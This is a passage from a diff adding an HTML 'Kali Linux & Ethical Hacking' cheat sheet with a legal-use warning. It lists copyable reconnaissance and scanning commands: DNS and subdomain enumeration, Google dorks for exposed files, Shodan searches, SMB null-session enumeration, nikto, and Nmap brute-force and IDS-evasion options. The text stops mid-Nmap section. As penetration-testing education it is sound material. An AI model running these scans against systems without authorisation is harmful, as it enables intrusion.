@@ -1,0 +1,1951 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kali Linux & Ethical Hacking Reference</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Rajdhani:wght@300;400;600&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #050a0e;
+    --surface: #0a1520;
+    --surface2: #0f1e2e;
+    --border: #1a3a5c;
+    --accent: #00ff88;
+    --accent2: #00ccff;
+    --accent3: #ff4444;
+    --accent4: #ffcc00;
+    --text: #c8e6f0;
+    --muted: #5a8a9f;
+    --glow: 0 0 20px rgba(0,255,136,0.3);
+    --glow2: 0 0 20px rgba(0,204,255,0.3);
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 16px;
+    line-height: 1.6;
+    overflow-x: hidden;
+  }
+
+  /* Animated background grid */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background-image:
+      linear-gradient(rgba(0,255,136,0.03) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(0,255,136,0.03) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+    z-index: 0;
+    animation: gridScroll 20s linear infinite;
+  }
+
+  @keyframes gridScroll {
+    0% { background-position: 0 0; }
+    100% { background-position: 40px 40px; }
+  }
+
+  /* Scanline effect */
+  body::after {
+    content: '';
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,0,0,0.05) 2px,
+      rgba(0,0,0,0.05) 4px
+    );
+    pointer-events: none;
+    z-index: 999;
+  }
+
+  /* HEADER */
+  header {
+    position: relative;
+    z-index: 10;
+    text-align: center;
+    padding: 60px 20px 40px;
+    border-bottom: 1px solid var(--border);
+    background: linear-gradient(180deg, rgba(0,255,136,0.05) 0%, transparent 100%);
+  }
+
+  .skull {
+    font-size: 4rem;
+    display: block;
+    animation: pulse 2s ease-in-out infinite;
+    filter: drop-shadow(0 0 15px var(--accent));
+  }
+
+  @keyframes pulse {
+    0%, 100% { transform: scale(1); filter: drop-shadow(0 0 15px var(--accent)); }
+    50% { transform: scale(1.05); filter: drop-shadow(0 0 30px var(--accent)); }
+  }
+
+  h1 {
+    font-family: 'Orbitron', monospace;
+    font-size: clamp(1.5rem, 5vw, 3.5rem);
+    font-weight: 900;
+    color: var(--accent);
+    text-shadow: 0 0 30px rgba(0,255,136,0.6);
+    letter-spacing: 4px;
+    margin: 20px 0 10px;
+    animation: flicker 4s ease-in-out infinite;
+  }
+
+  @keyframes flicker {
+    0%, 95%, 100% { opacity: 1; }
+    96% { opacity: 0.8; }
+    97% { opacity: 1; }
+    98% { opacity: 0.6; }
+    99% { opacity: 1; }
+  }
+
+  .subtitle {
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--accent2);
+    font-size: 1rem;
+    letter-spacing: 3px;
+    opacity: 0.8;
+  }
+
+  .warning-banner {
+    display: inline-block;
+    margin-top: 20px;
+    padding: 10px 30px;
+    border: 1px solid var(--accent3);
+    color: var(--accent3);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 2px;
+    background: rgba(255,68,68,0.08);
+    border-radius: 2px;
+    animation: borderPulse 2s ease-in-out infinite;
+  }
+
+  @keyframes borderPulse {
+    0%, 100% { border-color: var(--accent3); box-shadow: 0 0 10px rgba(255,68,68,0.2); }
+    50% { border-color: rgba(255,68,68,0.5); box-shadow: none; }
+  }
+
+  /* NAV */
+  nav {
+    position: sticky;
+    top: 0;
+    z-index: 100;
+    background: rgba(5,10,14,0.95);
+    backdrop-filter: blur(10px);
+    border-bottom: 1px solid var(--border);
+    padding: 12px 20px;
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    justify-content: center;
+  }
+
+  nav a {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--muted);
+    text-decoration: none;
+    padding: 5px 12px;
+    border: 1px solid transparent;
+    border-radius: 2px;
+    transition: all 0.2s;
+    letter-spacing: 1px;
+  }
+
+  nav a:hover {
+    color: var(--accent);
+    border-color: var(--accent);
+    background: rgba(0,255,136,0.05);
+    text-shadow: 0 0 10px rgba(0,255,136,0.5);
+  }
+
+  /* MAIN */
+  main {
+    position: relative;
+    z-index: 10;
+    max-width: 1400px;
+    margin: 0 auto;
+    padding: 40px 20px;
+  }
+
+  /* SECTIONS */
+  .section {
+    margin-bottom: 60px;
+    opacity: 0;
+    transform: translateY(20px);
+    animation: fadeIn 0.6s forwards;
+  }
+
+  @keyframes fadeIn {
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .section:nth-child(1) { animation-delay: 0.1s; }
+  .section:nth-child(2) { animation-delay: 0.2s; }
+  .section:nth-child(3) { animation-delay: 0.3s; }
+  .section:nth-child(4) { animation-delay: 0.4s; }
+  .section:nth-child(5) { animation-delay: 0.5s; }
+  .section:nth-child(6) { animation-delay: 0.6s; }
+  .section:nth-child(7) { animation-delay: 0.7s; }
+  .section:nth-child(8) { animation-delay: 0.8s; }
+  .section:nth-child(9) { animation-delay: 0.9s; }
+  .section:nth-child(10) { animation-delay: 1.0s; }
+  .section:nth-child(11) { animation-delay: 1.1s; }
+  .section:nth-child(12) { animation-delay: 1.2s; }
+
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 15px;
+    margin-bottom: 25px;
+    padding-bottom: 15px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .section-icon {
+    font-size: 1.8rem;
+    filter: drop-shadow(0 0 8px currentColor);
+  }
+
+  h2 {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.3rem;
+    font-weight: 700;
+    color: var(--accent2);
+    letter-spacing: 3px;
+    text-shadow: 0 0 15px rgba(0,204,255,0.4);
+  }
+
+  .section-line {
+    flex: 1;
+    height: 1px;
+    background: linear-gradient(90deg, var(--border), transparent);
+  }
+
+  /* CARDS GRID */
+  .cards-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+    gap: 16px;
+  }
+
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 20px;
+    transition: all 0.3s;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .card::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0;
+    width: 3px; height: 100%;
+    background: var(--accent);
+    opacity: 0;
+    transition: opacity 0.3s;
+  }
+
+  .card:hover {
+    border-color: rgba(0,255,136,0.3);
+    background: var(--surface2);
+    transform: translateY(-2px);
+    box-shadow: var(--glow);
+  }
+
+  .card:hover::before { opacity: 1; }
+
+  .card-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 0.75rem;
+    color: var(--accent4);
+    letter-spacing: 2px;
+    margin-bottom: 12px;
+    text-transform: uppercase;
+  }
+
+  .cmd-block {
+    background: #020608;
+    border: 1px solid rgba(0,255,136,0.15);
+    border-radius: 3px;
+    padding: 12px 14px;
+    margin: 6px 0;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+    color: var(--accent);
+    position: relative;
+    cursor: pointer;
+    transition: all 0.2s;
+    word-break: break-all;
+  }
+
+  .cmd-block:hover {
+    background: rgba(0,255,136,0.05);
+    border-color: var(--accent);
+  }
+
+  .cmd-block .prompt {
+    color: var(--accent3);
+    user-select: none;
+  }
+
+  .cmd-block .flag {
+    color: var(--accent2);
+  }
+
+  .cmd-block .comment {
+    color: var(--muted);
+    font-size: 0.75rem;
+    display: block;
+    margin-top: 4px;
+  }
+
+  .copy-hint {
+    position: absolute;
+    top: 6px; right: 8px;
+    font-size: 0.6rem;
+    color: var(--muted);
+    opacity: 0;
+    transition: opacity 0.2s;
+    font-family: 'Rajdhani', sans-serif;
+  }
+
+  .cmd-block:hover .copy-hint { opacity: 1; }
+
+  .desc {
+    font-size: 0.88rem;
+    color: var(--muted);
+    margin: 8px 0 4px;
+    font-weight: 300;
+  }
+
+  /* BIG INFO BOXES */
+  .info-box {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 24px;
+    margin-bottom: 16px;
+  }
+
+  .info-box h3 {
+    font-family: 'Orbitron', monospace;
+    font-size: 0.85rem;
+    color: var(--accent);
+    letter-spacing: 2px;
+    margin-bottom: 12px;
+  }
+
+  .info-box p {
+    color: var(--text);
+    font-size: 0.92rem;
+    line-height: 1.7;
+    font-weight: 300;
+  }
+
+  .tag {
+    display: inline-block;
+    padding: 2px 8px;
+    border-radius: 2px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.68rem;
+    letter-spacing: 1px;
+    margin: 2px;
+  }
+
+  .tag-green { background: rgba(0,255,136,0.1); color: var(--accent); border: 1px solid rgba(0,255,136,0.3); }
+  .tag-blue { background: rgba(0,204,255,0.1); color: var(--accent2); border: 1px solid rgba(0,204,255,0.3); }
+  .tag-red { background: rgba(255,68,68,0.1); color: var(--accent3); border: 1px solid rgba(255,68,68,0.3); }
+  .tag-yellow { background: rgba(255,204,0,0.1); color: var(--accent4); border: 1px solid rgba(255,204,0,0.3); }
+
+  /* TABLE */
+  .ref-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+  }
+
+  .ref-table th {
+    background: rgba(0,255,136,0.08);
+    color: var(--accent);
+    padding: 10px 14px;
+    text-align: left;
+    letter-spacing: 2px;
+    border: 1px solid var(--border);
+  }
+
+  .ref-table td {
+    padding: 9px 14px;
+    border: 1px solid rgba(26,58,92,0.5);
+    color: var(--text);
+    vertical-align: top;
+  }
+
+  .ref-table tr:hover td {
+    background: rgba(0,255,136,0.03);
+  }
+
+  .ref-table td:first-child {
+    color: var(--accent);
+    white-space: nowrap;
+  }
+
+  .ref-table td:nth-child(2) {
+    color: var(--accent2);
+  }
+
+  /* PHASE FLOW */
+  .phases {
+    display: flex;
+    gap: 0;
+    overflow-x: auto;
+    padding-bottom: 10px;
+  }
+
+  .phase {
+    flex: 1;
+    min-width: 140px;
+    padding: 20px 16px;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    text-align: center;
+    position: relative;
+  }
+
+  .phase:not(:last-child)::after {
+    content: '▶';
+    position: absolute;
+    right: -12px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: var(--accent);
+    font-size: 0.9rem;
+    z-index: 2;
+  }
+
+  .phase-num {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.5rem;
+    font-weight: 900;
+    color: var(--accent);
+    opacity: 0.3;
+  }
+
+  .phase-name {
+    font-family: 'Orbitron', monospace;
+    font-size: 0.65rem;
+    color: var(--accent2);
+    letter-spacing: 1px;
+    margin-top: 6px;
+  }
+
+  .phase-desc {
+    font-size: 0.78rem;
+    color: var(--muted);
+    margin-top: 6px;
+  }
+
+  /* SCROLLBAR */
+  ::-webkit-scrollbar { width: 6px; height: 6px; }
+  ::-webkit-scrollbar-track { background: var(--bg); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+  ::-webkit-scrollbar-thumb:hover { background: var(--accent); }
+
+  /* FOOTER */
+  footer {
+    position: relative;
+    z-index: 10;
+    text-align: center;
+    padding: 40px 20px;
+    border-top: 1px solid var(--border);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+  }
+
+  footer span { color: var(--accent); }
+
+  /* TOAST */
+  #toast {
+    position: fixed;
+    bottom: 30px;
+    right: 30px;
+    background: rgba(0,255,136,0.15);
+    border: 1px solid var(--accent);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    padding: 10px 20px;
+    border-radius: 3px;
+    z-index: 9999;
+    opacity: 0;
+    transform: translateY(10px);
+    transition: all 0.3s;
+    pointer-events: none;
+  }
+
+  #toast.show {
+    opacity: 1;
+    transform: translateY(0);
+  }
+
+  /* TERMINAL INTRO */
+  .terminal {
+    background: #020608;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 20px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin-bottom: 30px;
+  }
+
+  .terminal-bar {
+    display: flex;
+    gap: 6px;
+    margin-bottom: 16px;
+  }
+
+  .dot { width: 10px; height: 10px; border-radius: 50%; }
+  .dot-red { background: #ff5f57; }
+  .dot-yellow { background: #ffbd2e; }
+  .dot-green { background: #28ca41; }
+
+  .terminal-line {
+    color: var(--accent);
+    margin: 3px 0;
+  }
+
+  .terminal-line .t-muted { color: var(--muted); }
+  .terminal-line .t-blue { color: var(--accent2); }
+  .terminal-line .t-red { color: var(--accent3); }
+  .terminal-line .t-yellow { color: var(--accent4); }
+
+  .blink {
+    animation: blink 1s step-end infinite;
+  }
+
+  @keyframes blink {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0; }
+  }
+
+  @media (max-width: 600px) {
+    .cards-grid { grid-template-columns: 1fr; }
+    .phases { flex-direction: column; }
+    .phase:not(:last-child)::after { content: '▼'; right: 50%; top: auto; bottom: -12px; transform: translateX(50%); }
+  }
+</style>
+</head>
+<body>
+
+<div id="toast">📋 Copied to clipboard!</div>
+
+<header>
+  <span class="skull">💀</span>
+  <h1>KALI LINUX & ETHICAL HACKING</h1>
+  <div class="subtitle">// COMPLETE REFERENCE GUIDE FOR SECURITY PROFESSIONALS //</div>
+  <div class="warning-banner">⚠ FOR EDUCATIONAL PURPOSES ONLY — ONLY TEST ON SYSTEMS YOU OWN OR HAVE WRITTEN PERMISSION TO TEST ⚠</div>
+</header>
+
+<nav>
+  <a href="#intro">INTRO</a>
+  <a href="#phases">PHASES</a>
+  <a href="#recon">RECON</a>
+  <a href="#scanning">SCANNING</a>
+  <a href="#nmap">NMAP</a>
+  <a href="#web">WEB TESTING</a>
+  <a href="#password">PASSWORDS</a>
+  <a href="#exploit">EXPLOITATION</a>
+  <a href="#metasploit">METASPLOIT</a>
+  <a href="#post">POST-EXPLOIT</a>
+  <a href="#wireless">WIRELESS</a>
+  <a href="#forensics">FORENSICS</a>
+  <a href="#network">NETWORKING</a>
+  <a href="#linux">LINUX</a>
+  <a href="#tools">TOOLS LIST</a>
+</nav>
+
+<main>
+
+  <!-- INTRO -->
+  <section class="section" id="intro">
+    <div class="section-header">
+      <span class="section-icon">⚡</span>
+      <h2>WHAT IS ETHICAL HACKING?</h2>
+      <div class="section-line"></div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-bar">
+        <div class="dot dot-red"></div>
+        <div class="dot dot-yellow"></div>
+        <div class="dot dot-green"></div>
+      </div>
+      <div class="terminal-line"><span class="t-muted">root@kali</span>:<span class="t-blue">~</span># whoami</div>
+      <div class="terminal-line">ethical_hacker</div>
+      <div class="terminal-line"><span class="t-muted">root@kali</span>:<span class="t-blue">~</span># cat /etc/mission</div>
+      <div class="terminal-line"><span class="t-yellow">[*]</span> Find vulnerabilities before the bad guys do.</div>
+      <div class="terminal-line"><span class="t-yellow">[*]</span> Authorized access only.</div>
+      <div class="terminal-line"><span class="t-yellow">[*]</span> Document everything. Report responsibly.</div>
+      <div class="terminal-line"><span class="t-red">[!]</span> Unauthorized access is a CRIME.</div>
+      <div class="terminal-line"><span class="t-muted">root@kali</span>:<span class="t-blue">~</span># <span class="blink">█</span></div>
+    </div>
+
+    <div style="display:grid; grid-template-columns: repeat(auto-fill, minmax(300px, 1fr)); gap:16px;">
+      <div class="info-box">
+        <h3>🔵 WHITE HAT</h3>
+        <p>Ethical hackers hired to test systems. Work within legal boundaries with written authorization. Help organizations improve security.</p>
+      </div>
+      <div class="info-box">
+        <h3>⬛ BLACK HAT</h3>
+        <p>Malicious hackers who break into systems without permission. Face criminal charges, fines, and imprisonment worldwide.</p>
+      </div>
+      <div class="info-box">
+        <h3>🩶 GREY HAT</h3>
+        <p>Hackers who operate in a gray area — may find vulnerabilities without permission but don't exploit them maliciously.</p>
+      </div>
+      <div class="info-box">
+        <h3>📋 LEGAL REQUIREMENT</h3>
+        <p>Always obtain a signed <strong>Rules of Engagement (ROE)</strong> document and written authorization before any penetration testing engagement.</p>
+      </div>
+    </div>
+
+    <div style="margin-top:20px;">
+      <span class="tag tag-blue">CEH</span>
+      <span class="tag tag-blue">OSCP</span>
+      <span class="tag tag-blue">PNPT</span>
+      <span class="tag tag-blue">CompTIA Security+</span>
+      <span class="tag tag-blue">CompTIA PenTest+</span>
+      <span class="tag tag-green">TryHackMe</span>
+      <span class="tag tag-green">Hack The Box</span>
+      <span class="tag tag-green">PortSwigger Web Academy</span>
+      <span class="tag tag-yellow">VulnHub</span>
+      <span class="tag tag-yellow">PicoCTF</span>
+    </div>
+  </section>
+
+  <!-- PHASES -->
+  <section class="section" id="phases">
+    <div class="section-header">
+      <span class="section-icon">🔄</span>
+      <h2>PENETRATION TESTING PHASES</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="phases">
+      <div class="phase">
+        <div class="phase-num">01</div>
+        <div class="phase-name">RECONNAISSANCE</div>
+        <div class="phase-desc">Passive & active info gathering</div>
+      </div>
+      <div class="phase">
+        <div class="phase-num">02</div>
+        <div class="phase-name">SCANNING</div>
+        <div class="phase-desc">Port, service & vuln scanning</div>
+      </div>
+      <div class="phase">
+        <div class="phase-num">03</div>
+        <div class="phase-name">EXPLOITATION</div>
+        <div class="phase-desc">Gaining initial access</div>
+      </div>
+      <div class="phase">
+        <div class="phase-num">04</div>
+        <div class="phase-name">POST-EXPLOIT</div>
+        <div class="phase-desc">Privilege escalation & pivoting</div>
+      </div>
+      <div class="phase">
+        <div class="phase-num">05</div>
+        <div class="phase-name">REPORTING</div>
+        <div class="phase-desc">Document all findings</div>
+      </div>
+    </div>
+  </section>
+
+  <!-- RECON -->
+  <section class="section" id="recon">
+    <div class="section-header">
+      <span class="section-icon">🔍</span>
+      <h2>RECONNAISSANCE</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">WHOIS LOOKUP</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>whois <span class="flag">target.com</span>
+          <span class="comment"># Domain registration info</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>whois <span class="flag">192.168.1.1</span>
+          <span class="comment"># IP ownership info</span>
+        </div>
+        <p class="desc">Retrieve domain registration, owner contacts, name servers, and IP block information.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">DNS ENUMERATION</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nslookup <span class="flag">target.com</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>dig <span class="flag">target.com ANY</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>dnsx <span class="flag">-d target.com -a -aaaa -cname -mx -ns</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>fierce <span class="flag">--domain target.com</span>
+        </div>
+        <p class="desc">Enumerate DNS records: A, AAAA, MX, NS, CNAME, TXT, SOA records.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">SUBDOMAIN ENUMERATION</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sublist3r <span class="flag">-d target.com</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>amass enum <span class="flag">-d target.com</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>subfinder <span class="flag">-d target.com -all</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>assetfinder <span class="flag">target.com</span>
+        </div>
+        <p class="desc">Find subdomains using passive and active techniques including cert transparency logs.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">GOOGLE DORKS (OSINT)</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          site:<span class="flag">target.com</span> filetype:<span class="flag">pdf</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          site:<span class="flag">target.com</span> inurl:<span class="flag">admin</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          intitle:<span class="flag">"index of"</span> site:<span class="flag">target.com</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          site:<span class="flag">target.com</span> ext:<span class="flag">sql OR bak OR config</span>
+        </div>
+        <p class="desc">Advanced Google search operators to find exposed files, directories, and sensitive information.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">THEHARVESTTER & OSINT</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>theHarvester <span class="flag">-d target.com -b all</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>maltego
+          <span class="comment"># GUI OSINT tool</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>recon-ng
+          <span class="comment"># Modular OSINT framework</span>
+        </div>
+        <p class="desc">Gather emails, names, hosts, subdomains from public sources like Google, LinkedIn, Shodan.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">SHODAN & CENSYS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>shodan host <span class="flag">192.168.1.1</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>shodan search <span class="flag">"apache" country:"US"</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>shodan search <span class="flag">org:"Target Inc"</span>
+        </div>
+        <p class="desc">Search engine for internet-connected devices. Find exposed servers, cameras, ICS systems.</p>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- SCANNING -->
+  <section class="section" id="scanning">
+    <div class="section-header">
+      <span class="section-icon">📡</span>
+      <h2>SCANNING & ENUMERATION</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">HOST DISCOVERY</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ping <span class="flag">192.168.1.1</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>fping <span class="flag">-a -g 192.168.1.0/24</span>
+          <span class="comment"># Ping sweep</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>arp-scan <span class="flag">--localnet</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>netdiscover <span class="flag">-r 192.168.1.0/24</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">SERVICE ENUMERATION</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>enum4linux <span class="flag">-a 192.168.1.10</span>
+          <span class="comment"># SMB enumeration</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>smbclient <span class="flag">-L //192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>rpcclient <span class="flag">-U "" 192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>snmpwalk <span class="flag">-v2c -c public 192.168.1.10</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">VULNERABILITY SCANNING</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">--script vuln 192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nikto <span class="flag">-h http://192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>openvas
+          <span class="comment"># Full vulnerability scanner</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>lynis audit system
+          <span class="comment"># Local system audit</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- NMAP -->
+  <section class="section" id="nmap">
+    <div class="section-header">
+      <span class="section-icon">🗺️</span>
+      <h2>NMAP — NETWORK MAPPER</h2>
+      <div class="section-line"></div>
+    </div>
+
+    <div class="info-box" style="margin-bottom:20px;">
+      <h3>THE MOST ESSENTIAL TOOL IN NETWORK SECURITY</h3>
+      <p>Nmap (Network Mapper) is an open-source tool for network discovery and security auditing. It uses raw IP packets to determine hosts, services, OS versions, and more.</p>
+    </div>
+
+    <table class="ref-table" style="margin-bottom:20px;">
+      <thead>
+        <tr>
+          <th>COMMAND</th>
+          <th>FLAG</th>
+          <th>DESCRIPTION</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>nmap -sn</td><td>Ping Scan</td><td>Discover live hosts without port scanning</td></tr>
+        <tr><td>nmap -sS</td><td>SYN Scan</td><td>Stealthy half-open scan (requires root)</td></tr>
+        <tr><td>nmap -sT</td><td>TCP Connect</td><td>Full TCP connection scan</td></tr>
+        <tr><td>nmap -sU</td><td>UDP Scan</td><td>Scan UDP ports (slower)</td></tr>
+        <tr><td>nmap -sV</td><td>Version</td><td>Detect service/version info</td></tr>
+        <tr><td>nmap -O</td><td>OS Detection</td><td>Attempt to identify OS</td></tr>
+        <tr><td>nmap -A</td><td>Aggressive</td><td>OS, version, scripts, traceroute</td></tr>
+        <tr><td>nmap -p-</td><td>All Ports</td><td>Scan all 65535 ports</td></tr>
+        <tr><td>nmap -p 80,443</td><td>Specific</td><td>Scan specific ports</td></tr>
+        <tr><td>nmap -T0 to -T5</td><td>Timing</td><td>Speed from paranoid to insane</td></tr>
+        <tr><td>nmap -oN</td><td>Output Normal</td><td>Save output to file</td></tr>
+        <tr><td>nmap -oX</td><td>Output XML</td><td>Save output as XML</td></tr>
+        <tr><td>nmap --script</td><td>NSE Scripts</td><td>Run Nmap Scripting Engine scripts</td></tr>
+        <tr><td>nmap -f</td><td>Fragment</td><td>Fragment packets to evade IDS</td></tr>
+        <tr><td>nmap -D</td><td>Decoy</td><td>Use decoy IPs to mask scan</td></tr>
+      </tbody>
+    </table>
+
+    <div class="cards-grid">
+      <div class="card">
+        <div class="card-title">COMMON NMAP COMBOS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">-sV -sC -p- -T4 192.168.1.10</span>
+          <span class="comment"># Full detailed scan</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">-A -O -T4 192.168.1.10</span>
+          <span class="comment"># Aggressive scan</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">-sU --top-ports 1000 192.168.1.10</span>
+          <span class="comment"># Top UDP ports</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">--script smb-vuln* 192.168.1.10</span>
+          <span class="comment"># SMB vulnerabilities</span>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-title">NSE SCRIPT CATEGORIES</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">--script auth 192.168.1.10</span>
+          <span class="comment"># Auth bypass scripts</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">--script brute 192.168.1.10</span>
+          <span class="comment"># Brute force scripts</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nmap <span class="flag">--script discovery 192.168.1.10</span>
+          <span class="comment"># Service discovery</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
